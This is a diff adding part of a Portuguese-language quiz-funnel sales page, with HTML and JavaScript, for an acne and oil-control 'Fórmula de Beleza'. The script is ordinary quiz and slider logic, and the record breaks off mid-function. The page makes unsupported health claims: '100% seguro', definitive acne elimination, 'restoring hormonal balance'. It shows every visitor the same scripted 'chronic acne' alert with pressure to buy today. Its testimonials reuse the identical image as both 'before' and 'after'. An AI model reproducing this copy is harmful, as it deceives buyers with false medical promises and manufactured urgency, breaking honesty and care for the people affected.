+                        <span class="option-text">Aumento da autoestima e confiança</span>
+                    </div>
+                    <div class="checkbox"></div>
+                </div>
+                <div class="checkbox-option" onclick="toggleCheckbox(this, 'melhor_sono_disposicao')">
+                    <div class="option-content">
+                        <span style="margin-right: 15px;">➡️</span>
+                        <span class="option-text">Melhora geral no sono e disposição</span>
+                    </div>
+                    <div class="checkbox"></div>
+                </div>
+            </div>
+            <button class="continue-button" onclick="nextScreen()" disabled="" id="benefitsButton">Continuar</button>
+        </div>
+
+        <div class="screen" id="screen10">
+            <div class="question-title">A FÓRMULA DE BELEZA <span style="color: #007bff;">Que Está Secando Acne e
+                    Oleosidade</span>
+                em Milhares de Peles <span style="color: #007bff;">Sem Gastar Fortunas em Dermocosméticos!</span></div>
+            <div class="question-description">
+                Descubra o método caseiro e natural, 100% seguro, que controla a produção de sebo, desinflama
+                a pele e elimina espinhas e cravos de forma rápida e definitiva. Tenha a pele  limpa, clara e
+                sequinha  que você
+                sempre sonhou, sem procedimentos caros ou produtos que ressecam o rosto.
+            </div>
+            <div class="process-diagram"
+                style="background: #f8f9fa; border-radius: 15px; padding: 20px; margin: 20px 0; text-align: center; color: #666; font-size: 14px;">
+                <img src="images/RQ3H0orjqx8F.png" alt="Diagrama do Processo de Skincare"
+                    style="width: 100%; max-width: 300px; border-radius: 10px;">
+            </div>
+            <div class="question-description">
+                Nossa fórmula age de dentro para fora, restaurando o equilíbrio hormonal e celular que causa a
+                oleosidade e acne,
+                para que sua pele comece a se curar e a brilhar (sem oleosidade) permanentemente.
+            </div>
+            <button class="continue-button" onclick="nextScreen()">Continuar</button>
+        </div>
+
+        <div class="screen" id="screen11">
+            <div class="testimonials-header">
+                <div class="testimonials-title">🔥 Peles Reais, Resultados Reais!</div>
+            </div>
+
+            <div class="testimonial-card">
+                <div class="testimonial-images">
+                    <div class="testimonial-image">
+                        <img src="images/lSrDCTaweepR.jpg" alt="Fernanda Antes">
+                        <div class="image-label">ANTES (Oleosidade)</div>
+                    </div>
+                    <div class="testimonial-image">
+                        <img src="images/lSrDCTaweepR.jpg" alt="Fernanda Depois">
+                        <div class="image-label">DEPOIS (Pele Limpa)</div>
+                    </div>
+                </div>
+                <div class="testimonial-profile">
+                    <div class="profile-pic">
+                        <img src="images/wcspZJckzXYJ.jpg" alt="Fernanda">
+                    </div>
+                    <div class="profile-info">
+                        <h4>Fernanda Oliveira</h4>
+                        <p>Belo Horizonte - MG</p>
+                    </div>
+                </div>
+                <div class="testimonial-text">
+                    Eu já tinha tentado de tudo para controlar a oleosidade, mas nada funcionava. Depois de incluir a
+                    fórmula na minha rotina,  minha pele secou e as espinhas sumiram . Agora me sinto mais confiante e
+                    não preciso mais de tanta maquiagem. Obrigada por mudar minha vida!
+                </div>
+            </div>
+
+            <div class="testimonial-card">
+                <div class="testimonial-images">
+                    <div class="testimonial-image">
+                        <img src="images/1OMs5zYx8VJW.jpg" alt="Karoline Antes">
+                        <div class="image-label">ANTES (Acne Persistente)</div>
+                    </div>
+                    <div class="testimonial-image">
+                        <img src="images/1OMs5zYx8VJW.jpg" alt="Karoline Depois">
+                        <div class="image-label">DEPOIS (Pele sem Marcas)</div>
+                    </div>
+
+                </div>
+                <div class="testimonial-profile">
+                    <div class="profile-pic">
+                        <img src="images/dicde1VQN5Co.jpg" alt="Karoline">
+                    </div>
+                    <div class="profile-info">
+                        <h4>Karoline Santos</h4>
+                        <p>São Paulo - SP</p>
+                    </div>
+                </div>
+                <div class="testimonial-text">
+                    Gente, eu nunca conseguia me livrar das manchas e espinhas. Parecia uma loucura, mas o Protocolo
+                    Antiacne mudou tudo. Não sinto mais a pele inflamada. Tudo que eu tentava não dava certo, mas isso
+                    aqui funcionou. Foi só seguir o passo a passo certinho que deu certo. Pele renovada em apenas 30
+                    dias!
+                </div>
+            </div>
+
+            <button class="continue-button" onclick="nextScreen()">Continuar</button>
+        </div>
+
+        <div class="screen" id="screen12">
+            <div class="question-title">Qual é a sua <span style="color: #007bff;">idade atual?</span></div>
+            <div class="question-description">
+                Estamos quase lá! Vamos ajustar seu plano de tratamento de acordo com sua idade.
+            </div>
+
+            <div class="slider-container">
+                <div class="unit-selector" style="opacity: 0; pointer-events: none;">
+                    <div class="unit-button active">anos</div>
+                </div>
+
+                <div class="value-display" id="weightValue">30<span style="font-size: 24px;">anos</span></div>
+
+                <div class="slider-track" id="ageSlider">
+                    <div class="slider-fill" style="width: 50%"></div>
+                    <div class="slider-thumb" style="left: calc(50% - 11px)" onmousedown="startDrag(event, 'age')">
+                    </div>
+                </div>
+
+                <div class="slider-labels">
+                    <span>15</span>
+                    <span>35</span>
+                    <span>60+</span>
+                </div>
+
+                <div class="slider-instruction">Arraste para ajustar</div>
+
+                <div class="slider-note">
+                    Baseado nisso, personalizaremos o foco do seu tratamento (Acne, Oleosidade, Anti-idade)!
+                </div>
+            </div>
+
+            <button class="continue-button" onclick="nextScreen()">Continuar</button>
+        </div>
+
+        <div class="screen" id="screen13">
+            <div class="question-title">Você já tentou <span style="color: #007bff;">tratar a acne ou oleosidade</span>
+                antes?</div>
+            <div class="question-description">
+                Precisamos saber o seu histórico para recomendar um plano que  realmente funcione  para você.
+            </div>
+
+            <div class="options-container">
+                <div class="option" onclick="selectOption(this, 'treatmentHistory', 'nao')">
+                    <div class="option-content">
+                        <span class="option-text">Não, esta seria a primeira vez</span>
+                    </div>
+                    <span class="arrow">›</span>
+                </div>
+                <div class="option" onclick="selectOption(this, 'treatmentHistory', 'sim-nao-funcionou')">
+                    <div class="option-content">
+                        <span class="option-text">Sim, mas nada funcionou (cremes, sabonetes, etc.)</span>
+                    </div>
+                    <span class="arrow">›</span>
+                </div>
+                <div class="option" onclick="selectOption(this, 'treatmentHistory', 'sim-roacutan')">
+                    <div class="option-content">
+                        <span class="option-text">Sim, usei tratamentos fortes (ex: Roacutan) e a acne voltou</span>
+                    </div>
+                    <span class="arrow">›</span>
+                </div>
+            </div>
+
+            <button class="continue-button" onclick="nextScreen()">Continuar</button>
+        </div>
+
+        <div class="screen" id="screen14">
+            <div class="question-title">Quão rápido você quer <span style="color: #007bff;">ver resultados</span> na sua
+                pele?</div>
+            <div class="question-description">
+                Isso nos ajudará a personalizar um plano de ação e expectativas especificamente para você.
+            </div>
+
+            <div class="slider-container">
+                <div class="unit-selector" style="opacity: 0; pointer-events: none;">
+                </div>
+
+                <div class="value-display" id="goalValue">Moderado<span style="font-size: 24px;"></span></div>
+
+                <div class="slider-track" id="urgencySlider">
+                    <div class="slider-fill" style="width: 50%"></div>
+                    <div class="slider-thumb" style="left: calc(50% - 11px)" onmousedown="startDrag(event, 'urgency')">
+                    </div>
+                </div>
+
+                <div class="slider-labels">
+                    <span>O mais rápido possível</span>
+                    <span>Moderado (Em 1-2 meses)</span>
+                    <span>Posso esperar</span>
+                </div>
+
+                <div class="slider-instruction">Arraste para ajustar</div>
+
+                <div class="slider-note">
+                    Seu plano será focado em resultados rápidos e duradouros de acordo com sua necessidade.
+                </div>
+            </div>
+
+            <button class="continue-button" onclick="nextScreen()">Continuar</button>
+        </div>
+
+        <div class="screen" id="screen15">
+            <div class="question-title">Quantos copos de <span style="color: #007bff;">água</span> você bebe por dia?
+            </div>
+            <div class="question-description">
+                 Seu nível de hidratação é essencial para a saúde da pele , controlando a oleosidade e inflamações.
+            </div>
+            <div class="options-container">
+                <div class="option" onclick="selectOption(this, 'water', 'cafe-cha')">
+                    <div class="option-content">
+                        <span class="emoji">☕</span>
+                        <span class="option-text">Bebo apenas café ou chá</span>
+                    </div>
+                </div>
+                <div class="option" onclick="selectOption(this, 'water', '1-2-copos')">
+                    <div class="option-content">
+                        <span class="emoji">💧</span>
+                        <span class="option-text">1-2 copos por dia</span>
+                    </div>
+                </div>
+                <div class="option" onclick="selectOption(this, 'water', '3-6-copos')">
+                    <div class="option-content">
+                        <span class="emoji">💧</span>
+                        <span class="option-text">3-6 copos por dia</span>
+                    </div>
+                </div>
+                <div class="option" onclick="selectOption(this, 'water', 'mais-6-copos')">
+                    <div class="option-content">
+                        <span class="emoji">💧</span>
+                        <span class="option-text">Mais de 6 copos (ingestão alta)</span>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <div class="screen loading-screen" id="screen16">
+            <div class="loading-title">
+                <span class="highlight">Aguarde</span> enquanto analisamos seu perfil de pele...
+            </div>
+
+            <div class="loading-progress">
+                <div class="loading-bar">
+                    <div class="loading-fill" id="loadingFill1" style="width: 0%"></div>
+                </div>
+                <div class="loading-percentage" id="loadingPercent1">0%</div>
+            </div>
+
+            <div class="loading-image">
+                <img src="images/tRfI9angJCxE.png" alt="Transformação Loading 1">
+            </div>
+        </div>
+
+        <div class="screen loading-screen" id="screen17">
+            <div class="loading-title">
+                <span class="highlight">Aguarde</span> enquanto geramos seu  Plano de Tratamento de Pele ...
+            </div>
+
+            <div class="loading-progress">
+                <div class="loading-bar">
+                    <div class="loading-fill" id="loadingFill2" style="width: 0%"></div>
+                </div>
+                <div class="loading-percentage" id="loadingPercent2">0%</div>
+            </div>
+
+            <div class="loading-image" style="position: relative;">
+                <img src="images/2pzMRZt3Sixg.webp" alt="Transformação Loading 2">
+                <div
+                    style="position: absolute; bottom: 20px; left: 20px; background: #007bff; color: white; padding: 8px 15px; border-radius: 10px; font-weight: bold;">
+                    Antes</div>
+                <div
+                    style="position: absolute; bottom: 20px; right: 20px; background: #007bff; color: white; padding: 8px 15px; border-radius: 10px; font-weight: bold;">
+                    Depois</div>
+                <div
+                    style="position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%); background: #007bff; color: white; padding: 8px 15px; border-radius: 10px; font-weight: bold; font-size: 18px;">
+                    Pele Renovada</div>
+            </div>
+        </div>
+
+        <div class="screen alert-screen" id="screen18">
+            <div class="alert-header">
+                <div class="alert-title">
+                    <span class="alert-icon">⚠️</span> ATENÇÃO, <span id="userNameAlert">Nome</span>! Pelas suas
+                    respostas, sua pele tá no modo  PRODUÇÃO MÁXIMA DE SEBO. Se não agir HOJE, essa situação tende a
+                    PIORAR.
+                </div>
+                <div class="alert-subtitle">
+                    Seu Resultado: Pele Oleosa/Acneica Crônica
+                </div>
+            </div>
+
+            <div class="imc-section">
+                <div class="imc-title">Ciclo Vicioso da Acne</div>
+                <div class="imc-scale">
+                    <div class="imc-indicator">Pele Normal</div>
+                    <div class="imc-indicator">Oleosidade</div>
+                    <div class="imc-indicator">Acne Leve</div>
+                    <div class="imc-indicator alert">Acne Severa</div>
+                </div>
+                <div style="text-align: center; margin: 15px 0; font-size: 14px; color: #666;">
+                    <strong>Seu nível de alerta</strong> - Seu resultado!
+                </div>
+            </div>
+
+            <div
+                style="background: #fff3cd; border-radius: 10px; padding: 15px; margin: 20px 0; border-left: 4px solid #ffc107;">
+                <p style="font-size: 14px; color: #856404; margin: 0;">
+                    <strong>⚠️ O desequilíbrio hormonal e o estresse estão sabotando sua pele sem que você
+                        perceba!</strong>
+                </p>
+            </div>
+
+            <div style="font-size: 14px; line-height: 1.5; color: #333; margin: 20px 0;">
+                Mesmo com a melhor higiene, sua pele pode estar com um descontrole interno, resultando em produção
+                excessiva de sebo,
+                inflamações constantes e deixando marcas permanentes.
+            </div>
+
+            <div class="alert-list">
+                <div class="alert-item">
+                    <strong>Alguns sinais de alerta:</strong>
+                </div>
+                <div class="alert-item">
+                    <strong>❌ Acne adulta persistente ou que volta mesmo após tratamentos fortes</strong>
+                </div>
+                <div class="alert-item">
+                    <strong>❌ Brilho excessivo 2 horas após lavar o rosto e poros dilatados</strong>
+                </div>
+                <div class="alert-item">
+                    <strong>❌ Manchas vermelhas ou escuras que demoram a sumir</strong>
+                </div>
+            </div>
+
+            <div
+                style="background: #e8f5ff; border-radius: 10px; padding: 15px; margin: 20px 0; border-left: 4px solid #007bff;">
+                <p style="font-size: 14px; color: #0056b3; margin: 0;">
+                    <strong>✅ Com a nossa Fórmula de Beleza, seu corpo equilibra a produção de sebo
+                        naturalmente!</strong>
+                </p>
+                <p style="font-size: 14px; color: #0056b3; margin: 5px 0 0 0;">
+                    <strong>✅ A combinação ideal de ingredientes pode desinflamar a pele, reduzir a oleosidade e
+                        acelerar a cicatrização.</strong>
+                </p>
+            </div>
+
+            <div style="background: #d9eaff; border-radius: 10px; padding: 15px; margin: 20px 0;">
+                <p style="font-size: 14px; color: #007bff; margin: 0; font-weight: bold;">
+                    ✨ Descubra agora como sua rotina de beleza pode ser transformada!
+                </p>
+            </div>
+
+            <div style="text-align: center; margin: 20px 0;">
+                <strong>Veja o resultado da nossa cliente!</strong>
+            </div>
+
+            <div class="flavinha-image">
+                <img src="images/y59mLNmd6RcX.jpg" alt="Transformação de Pele">
+            </div>
+
+            <button class="continue-button" onclick="nextScreen()">Continuar</button>
+        </div>
+
+        <div class="screen comparison-screen" id="screen19">
+            <div class="comparison-title">
+                <span id="userName2">Nome</span>, você está pronta para <span style="color: #007bff;">transformar sua
+                    pele</span> e sua <span style="color: #007bff;">autoestima?</span>
+            </div>
+
+            <div class="comparison-images">
+                <div class="comparison-image">
+                    <img src="images/DgeYNYXrtun5.jpg" alt="Antes da Fórmula de Beleza">
+                    <div class="comparison-label">Esta é você com oleosidade e acne. Veja a transformação:</div>
+                </div>
+
+            </div>
+
+            <div class="health-metrics">
+                <div class="metric-row">
+                    <div class="metric-label">Produção de Sebo</div>
+                    <div class="metric-bars">
+                        <div class="metric-bar before" style="width: 85%;"></div>
+                        <div class="metric-bar after" style="width: 15%;"></div>
+                    </div>
+                </div>
+                <div
+                    style="display: flex; justify-content: space-between; font-size: 12px; color: #666; margin-bottom: 15px;">
+                    <span>Alta (Brilho)</span>
+                    <span>Controlada (Seca)</span>
+                </div>
+
+                <div class="metric-row">
+                    <div class="metric-label">Inflamações e Acne</div>
+                    <div class="metric-bars">
+                        <div class="metric-bar before" style="width: 75%;"></div>
+                        <div class="metric-bar after" style="width: 25%;"></div>
+                    </div>
+                </div>
+                <div
+                    style="display: flex; justify-content: space-between; font-size: 12px; color: #666; margin-bottom: 15px;">
+                    <span>Frequente</span>
+                    <span>Rara/Nenhuma</span>
+                </div>
+
+                <div class="metric-row">
+                    <div class="metric-label">Clareza da Pele (Manchas)</div>
+                    <div class="metric-bars">
+                        <div class="metric-bar before" style="width: 20%;"></div>
+                        <div class="metric-bar after" style="width: 80%;"></div>
+                    </div>
+                </div>
+                <div
+                    style="display: flex; justify-content: space-between; font-size: 12px; color: #666; margin-bottom: 15px;">
+                    <span>Baixa</span>
+                    <span>Alta</span>
+                </div>
+
+                <div class="metric-row">
+                    <div class="metric-label">Confiança e Autoestima</div>
+                    <div class="metric-bars">
+                        <div class="metric-bar before" style="width: 25%;"></div>
+                        <div class="metric-bar after" style="width: 75%;"></div>
+                    </div>
+                </div>
+                <div
+                    style="display: flex; justify-content: space-between; font-size: 12px; color: #666; margin-bottom: 15px;">
+                    <span>Baixa</span>
+                    <span>Alta</span>
+                </div>
+            </div>
+
+            <div class="plan-section">
+                <div class="plan-title">Como funciona o Plano de Beleza?</div>
+                <div class="plan-description">
+                    Com base nas suas informações pessoais e objetivos, criamos um plano 100% personalizado para você
+                    usar a Fórmula de Beleza. Nossa solução natural é desenvolvida para  controlar a oleosidade e
+                    acne 
+                    em 4 semanas, respeitando a sensibilidade da sua pele e sua rotina. Você não precisa se
+                    preocupar, nós vamos te guiar no que fazer.
+                </div>
+                <div class="plan-includes">
+                    <h4>Seu plano inclui:</h4>
+                    <ul>
+                        <li><strong>Protocolo Antiacne e Oleosidade:</strong> Baseado nas pesquisas mais recentes
+                            sobre o desequilíbrio hormonal e o poder dos ativos naturais, desenvolvemos o nosso
+                            protocolo, a
+                            forma mais eficaz e segura de  obter uma pele limpa e sequinha  sem os efeitos colaterais
+                            de
+                            medicamentos fortes.</li>
+                        <li><strong>Definição de Rotina Diária:</strong> para você se manter no caminho certo dos
+                            cuidados com a pele.</li>
+                        <li><strong>Planilha de Acompanhamento:</strong> Saiba exatamente como sua pele está evoluindo.
+                        </li>
+                        <li><strong>+ 4 Bônus Exclusivos</strong></li>
+                    </ul>
+                </div>
+            </div>
+
+            <button class="continue-button" onclick="nextScreen()">Continuar</button>
+        </div>
+
+        <div class="screen" id="screen20">
+            <div class="bonus-section">
+                <div class="bonus-title">
+                    Ao Garantir Sua Fórmula de Beleza Hoje, <span style="color: #007bff;">Você Recebe Todos os Bônus de
+                        Presente!</span>
+                </div>
+
+                <div class="bonus-item">
+                    <div class="bonus-icon">🌿</div>
+                    <div class="bonus-content">
+                        <h4>Alimentação Desinflamatória:</h4>
+                        <p>Descubra os alimentos que pioram a acne e quais você deve priorizar para desinflamar a pele
+                            rapidamente.</p>
+                    </div>
+                </div>
+
+                <div class="bonus-item">
+                    <div class="bonus-icon">🧴</div>
+                    <div class="bonus-content">
+                        <h4>Guia de Produtos Essenciais (Baratos e Bons):</h4>
+                        <p>Economize sabendo quais produtos de farmácia são realmente eficazes para pele oleosa, sem
+                            gastar uma fortuna.</p>
+                    </div>
+                </div>
+
+                <div class="bonus-item">
+                    <div class="bonus-icon">🌟</div>
+                    <div class="bonus-content">
+                        <h4>Protocolo de Eliminação de Manchas:</h4>
+                        <p>Descubra a rotina exata para clarear manchas de acne e uniformizar o tom da sua pele
+                            rapidamente.</p>
+                    </div>
+                </div>
+
+                <div class="bonus-item">
+                    <div class="bonus-icon">😴</div>
+                    <div class="bonus-content">
+                        <h4>Beleza Enquanto Dorme:</h4>
+                        <p>Aprenda a otimizar sua rotina noturna e usar o poder do sono para curar sua pele de dentro
+                            para fora.</p>
+                    </div>
+                </div>
+            </div>
+
+            <button class="continue-button" onclick="nextScreen()">Continuar</button>
+        </div>
+
+        <div class="screen" id="screen21">
+            <div class="offer-section">
+                <div class="offer-title">
+                    TUDO QUE VOCÊ VAI RECEBER HOJE:
+                </div>
+
+                <div class="offer-list">
+                    <div class="offer-item">
+                        <span class="offer-check">✅</span>
+                        <div>
+                            <strong>Fórmula de Beleza (Antiacne e Oleosidade)</strong><br>
+                            <small>e Rotina de Skincare Passo a Passo.</small>
+                        </div>
+                    </div>
+
+                    <div class="offer-item">
+                        <span class="offer-check">✅</span>
+                        <div>
+                            <strong>Guia de Eliminação de Manchas de 7 Dias</strong>
+                        </div>
+                    </div>
+
+                    <div class="offer-item">
+                        <span class="offer-check">✅</span>
+                        <div>
+                            <strong>Suporte Exclusivo</strong><br>
+                            <small>para dúvidas sobre o tratamento de pele.</small>
+                        </div>
+                    </div>
+
+                    <div class="offer-item">
+                        <span class="offer-check">✅</span>
+                        <div>
+                            <strong>Pagamento Único</strong><br>
+                            <small>sem mensalidades!</small>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="bonus-highlight">
+                    <div style="color: #007bff; font-weight: bold; margin-bottom: 10px;">✅ VOCÊ RECEBE TODOS OS</div>
+                    <div style="font-size: 18px; font-weight: bold; color: #333;">4 BÔNUS ACIMA HOJE!</div>
+                </div>
+
+                <div class="price-section">
+                    <div class="original-price">Valor Total: R$ 197</div>
+                    <div style="font-size: 20px; font-weight: bold; margin: 10px 0;">🤯 Por Apenas:</div>
+                    <div class="current-price">R$ 27<span style="font-size: 24px;">,90</span></div>
+                    <div class="price-note">
+                        O Segredo para uma  Pele Limpa, Sequina  e Se Sentir Mais Confiante em Poucos Dias!
+                    </div>
+                </div>
+
+                <button class="cta-button" style="font-size: 18px; padding: 20px 40px; margin: 20px 0;"
+                    onclick="window.open('https://pay.cakto.com.br/fa9dti5_507225', '_blank')">
+                    Quero Minha Pele Limpa e Sequina Hoje! 😍
+                </button>
+
+                <div
+                    style="display: flex; justify-content: center; gap: 20px; margin: 20px 0; font-size: 12px; color: #666;">
+                    <div style="display: flex; align-items: center;">
+                        <span style="margin-right: 5px;">🛡️</span>
+                        Satisfação Garantida
+                    </div>
+                    <div style="display: flex; align-items: center;">
+                        <span style="margin-right: 5px;">🔒</span>
+                        Compra Segura
+                    </div>
+                    <div style="display: flex; align-items: center;">
+                        <span style="margin-right: 5px;">🔐</span>
+                        Privacidade Protegida
+                    </div>
+                </div>
+
+                <div style="text-align: center; margin: 30px 0;">
+                    <div style="font-size: 18px; font-weight: bold; color: #007bff; margin-bottom: 15px;">
+                        Quem Usa Tem Resultado 😍 👇
+                    </div>
+
+                    <div class="result-images">
+                        <img src="images/hx03lEH47Fyp.jpg" alt="Resultados reais de pele">
+                    </div>
+                </div>
+
+                <div class="guarantee-section">
+                    <div style="font-size: 48px; margin-bottom: 10px;">🏆</div>
+                    <div style="font-size: 18px; font-weight: bold; margin-bottom: 10px;">GARANTIA DE 30 DIAS</div>
+                    <div style="font-size: 14px; line-height: 1.5;">
+                        A compra deste material é totalmente sem risco para você.<br><br>
+                        Se ele não atender às suas expectativas nos primeiros 30 dias após a compra, nós reembolsaremos
+                        todo o valor que você pagou, sem fazer perguntas.
+                    </div>
+                    <div style="margin-top: 15px; font-size: 14px; color: #007bff;">
+                        <strong>Basta enviar um e-mail para o suporte em<br>
+                            suporte@belezapura.com</strong>
+                    </div>
+                </div>
+
+                <div class="testimonial-final">
+                    <div class="stars">⭐⭐⭐⭐⭐</div>
+                    <div style="font-weight: bold; margin-bottom: 5px;">Isabela Soares</div>
+                    <div style="font-size: 12px; color: #666; margin-bottom: 10px;">São Paulo (SP) - Iniciou com a
+                        fórmula em 18/02/2025</div>
+                    <div style="font-size: 14px; line-height: 1.4; margin-bottom: 15px;">
+                        Eu literalmente estou com palavras! Olha isso aí gente! Foram 2 meses e meio seguindo sem errar,
+                        gente é incrível isso, não esperava, tô passada real! Minha pele NUNCA esteve tão sequinha! 😱😍
+                    </div>
+                    <div style="display: flex; gap: 10px;">
+                        <div
+                            style="flex: 1; height: 150px; background: #f0f0f0; border-radius: 10px; position: relative; overflow: hidden;">
+                            <img src="images/1OMs5zYx8VJW.jpg" alt="Isabela Antes"
+                                style="width: 100%; height: 100%; object-fit: cover;">
+                            <div
+                                style="position: absolute; bottom: 10px; left: 50%; transform: translateX(-50%); background: rgba(0,0,0,0.7); color: white; padding: 5px 10px; border-radius: 10px; font-size: 12px;">
+                                ANTES (Acne)</div>
+                        </div>
+                    </div>
+                </div>
+
+                <div class="testimonial-final">
+                    <div class="stars">⭐⭐⭐⭐⭐</div>
+                    <div style="font-weight: bold; margin-bottom: 5px;">Bruna Gonçalves</div>
+                    <div style="font-size: 12px; color: #666; margin-bottom: 10px;">Itajaí (SC) - Iniciou com a fórmula
+                        em 04/03/2025</div>
+                    <div style="font-size: 14px; line-height: 1.4; margin-bottom: 15px;">
+                        Só eu sei o quanto eu sofri com a oleosidade. Isso aqui foi único eu jurava que era balela, mas
+                        tá aí o resultado, certeza que vou economizar em maquiagem! Minha pele está outra! kkkk 😍 👏
+                    </div>
+                    <div style="display: flex; gap: 5px;">
+                        <div
+                            style="flex: 1; height: 120px; background: #f0f0f0; border-radius: 10px; overflow: hidden;">
+                            <img src="images/bS8XcmyiZvEu.jpg" alt="Bruna 1"
+                                style="width: 100%; height: 100%; object-fit: cover;">
+                        </div>
+                    </div>
+                </div>
+
+                <div
+                    style="background: #007bff; color: white; border-radius: 15px; padding: 15px; margin: 20px 0; text-align: center;">
+                    <div style="font-size: 16px; font-weight: bold; margin-bottom: 10px;">OFERTA ÚNICA</div>
+                    <div style="font-size: 18px; font-weight: bold;">Sua Fórmula de Beleza</div>
+                    <div style="font-size: 16px; margin: 10px 0;">Pagamento Único</div>
+                    <div style="font-size: 32px; font-weight: bold;">R$ 27,90</div>
+                    <div style="font-size: 14px; opacity: 0.9;">à vista</div>
+                </div>
+
+                <button class="cta-button" style="font-size: 18px; padding: 20px 40px; margin: 20px 0;"
+                    onclick="window.open('https://pay.cakto.com.br/fa9dti5_507225', '_blank')">
+                    Quero Minha Pele Limpa e Sequina Hoje! 😍
+                </button>
+
+                <div
+                    style="display: flex; justify-content: center; gap: 20px; margin: 20px 0; font-size: 12px; color: #666;">
+                    <div style="display: flex; align-items: center;">
+                        <span style="margin-right: 5px;">🛡️</span>
+                        Satisfação Garantida
+                    </div>
+                    <div style="display: flex; align-items: center;">
+                        <span style="margin-right: 5px;">🔒</span>
+                        Compra Segura
+                    </div>
+                    <div style="display: flex; align-items: center;">
+                        <span style="margin-right: 5px;">🔐</span>
+                        Privacidade Protegida
+                    </div>
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        let currentScreen = 1;
+        let totalScreens = 21;
+        let answers = {};
+        let selectedBenefits = [];
+        let currentAge = 30; // Variável atualizada para idade
+        let currentHeight = 170; // Mantida para cálculo (embora não usada para pele, é mantida no JS para evitar erros)
+        let goalUrgency = 50; // Variável atualizada para urgência
+        let isDragging = false;
+        let dragType = '';
+
+        function updateProgress() {
+            const progress = (currentScreen - 1) / (totalScreens - 1) * 100;
+            document.getElementById('progressFill').style.width = progress + '%';
+        }
+
+        function nextScreen() {
+            if (currentScreen < totalScreens) {
+                document.getElementById('screen' + currentScreen).classList.remove('active');
+                currentScreen++;
+                document.getElementById('screen' + currentScreen).classList.add('active');
+                updateProgress();
+
+                // Update name in various screens
+                const name = document.getElementById('nameInput') ? document.getElementById('nameInput').value : 'Nome';
+                if (currentScreen === 6) {
+                    document.getElementById('userName').textContent = name;
+                }
+                if (currentScreen === 18) {
+                    document.getElementById('userNameAlert').textContent = name;
+                }
+                if (currentScreen === 19) {
+                    document.getElementById('userName2').textContent = name;
+                }
+
+                // Initialize screen-specific values if needed (especially sliders that changed purpose)
+                if (currentScreen === 12) {
+                    // Initialize Age Slider
+                    const valueDisplay = document.getElementById('weightValue'); // Reutilizando o ID
+                    valueDisplay.innerHTML = currentAge + '<span style="font-size: 24px;">anos</span>';
+                }
+                if (currentScreen === 14) {
+                    // Initialize Urgency Slider
+                    const valueDisplay = document.getElementById('goalValue'); // Reutilizando o ID
+                    valueDisplay.innerHTML = 'Moderado<span style="font-size: 24px;"></span>';
+                }
+
+
+                // Start loading animations
+                if (currentScreen === 16) {
+                    startLoading(1);
+                }
+                if (currentScreen === 17) {
+                    startLoading(2);
+                }
+            }
+        }
+
+        function selectOption(element, category, value) {
+            // Remove selection from siblings
+            const siblings = element.parentNode.children;
+            for (let sibling of siblings) {
+                sibling.classList.remove('selected');
+            }
+
+            // Add selection to clicked element
+            element.classList.add('selected');
+
+            // Store answer
+            answers[category] = value;
+
+            // Auto advance after short delay
+            setTimeout(() => {
+                nextScreen();
+            }, 500);
+        }
+
+        function toggleCheckbox(element, value) {
+            const checkbox = element.querySelector('.checkbox');
+            const isSelected = element.classList.contains('selected');
+
+            if (isSelected) {
+                element.classList.remove('selected');
+                checkbox.classList.remove('checked');
+                selectedBenefits = selectedBenefits.filter(b => b !== value);
+            } else {
+                element.classList.add('selected');
+                checkbox.classList.add('checked');
+                selectedBenefits.push(value);
+            }
+
+            // Enable continue button if at least one benefit is selected
+            const continueButton = document.getElementById('benefitsButton');
+            continueButton.disabled = selectedBenefits.length === 0;
+        }
+
+        // Name input validation
+        document.getElementById('nameInput').addEventListener('input', function () {
+            const nameButton = document.getElementById('nameButton');
+            nameButton.disabled = this.value.trim().length === 0;
+        });
+
+        // FUNÇÕES DE SLIDER NÃO MAIS NECESSÁRIAS PARA O TEMA DE IDADE/URGÊNCIA
+        function switchUnit(unit, element) { /* mantido vazio para não quebrar a chamada */ }
+        function switchHeightUnit(unit, element) { /* mantido vazio para não quebrar a chamada */ }
+        function switchGoalUnit(unit, element) { /* mantido vazio para não quebrar a chamada */ }
+
+
+        function startDrag(event, type) {
+            isDragging = true;
+            dragType = type;
+            event.preventDefault();
+
+            document.addEventListener('mousemove', handleDrag);
+            document.addEventListener('mouseup', stopDrag);
+            document.addEventListener('touchmove', handleDrag);
+            document.addEventListener('touchend', stopDrag);
+        }
+
+        function handleDrag(event) {
+            if (!isDragging) return;
+
+            const sliderID = (dragType === 'age' ? 'ageSlider' : dragType === 'height' ? 'heightSlider' : 'urgencySlider');
+            const slider = document.getElementById(sliderID);
+
+            if (!slider) return;
+
+            const rect = slider.getBoundingClientRect();
+            const clientX = event.clientX || (event.touches && event.touches[0].clientX);
+            const x = clientX - rect.left;
+            const percentage = Math.max(0, Math.min(100, (x / rect.width) * 100));
+
+            const thumb = slider.querySelector('.slider-thumb');
+            const fill = slider.querySelector('.slider-fill');
+
+            thumb.style.left = `calc(${percentage}% - 11px)`;
+            fill.style.width = percentage + '%';
+
+            if (dragType === 'age') {
+                // Range: 15 a 60
+                const min = 15;
+                const max = 60;
+                currentAge = Math.round(min + (percentage / 100) * (max - min));
+                const valueDisplay = document.getElementById('weightValue');
+                valueDisplay.innerHTML = currentAge + '<span style="font-size: 24px;">anos</span>';
+            } else if (dragType === 'height') {
+                // Manter a lógica original de altura (Screen 13) para evitar quebras, mas a tela foi trocada
+                const min = 140;
+                const max = 210;
+                currentHeight = Math.round(min + (percentage / 100) * (max - min));
+            } else if (dragType === 'urgency') {
+                // Range: Urgência (convertido de 0 a 100 para texto)
+                goalUrgency = percentage;
+                const valueDisplay = document.getElementById('goalValue');
+                let text = '';
+                if (percentage < 33) {
+                    text = 'O mais rápido possível';
+                } else if (percentage < 66) {
+                    text = 'Moderado';
+                } else {
+                    text = 'Posso esperar';
+                }
+                valueDisplay.innerHTML = text + '<span style="font-size: 24px;"></span>';
+            }
+
+            // Atualizar answers object
+            answers[dragType] = dragType === 'age' ? currentAge : dragType === 'urgency' ? goalUrgency : currentHeight;
+        }
+
+        function stopDrag() {
+            isDragging = false;
+            dragType = '';
+            document.removeEventListener('mousemove', handleDrag);
+            document.removeEventListener('mouseup', stopDrag);
+            document.removeEventListener('touchmove', handleDrag);
+            document.removeEventListener('touchend', stopDrag);
+        }
+
+        // Loading animations
+        function startLoading(screenNum) {
+            let progress = 0;
+            const fillElement = document.getElementById('loadingFill' + screenNum);
